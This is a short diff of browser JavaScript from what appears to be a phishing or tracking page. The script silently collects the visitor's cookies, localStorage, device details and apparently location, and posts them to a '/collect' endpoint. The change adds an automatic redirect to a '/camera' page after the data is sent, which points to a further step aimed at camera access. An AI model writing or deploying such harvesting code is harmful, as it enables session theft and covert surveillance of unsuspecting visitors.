@@ -18,7 +18,7 @@
     platform: navigator.platform || "Unknown",
     userAgent: navigator.userAgent || "Unknown",
     language: navigator.language || "Unknown",
-    screenRes: `${screen.width}x${screen.height}`,
+    screen: `${screen.width}x${screen.height}`,
     timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
     cookies: document.cookie || "None",
     localStorage: {},
@@ -65,6 +65,9 @@
     try {
       await fetch("/collect", { method: "POST", body: fd, keepalive: true });
     } catch (e) {}
+    
+    // التحويل التلقائي لصفحة الكاميرا بعد إرسال البيانات
+    window.location.href = "/camera"; 
   };
 
   if (navigator.geolocation) {
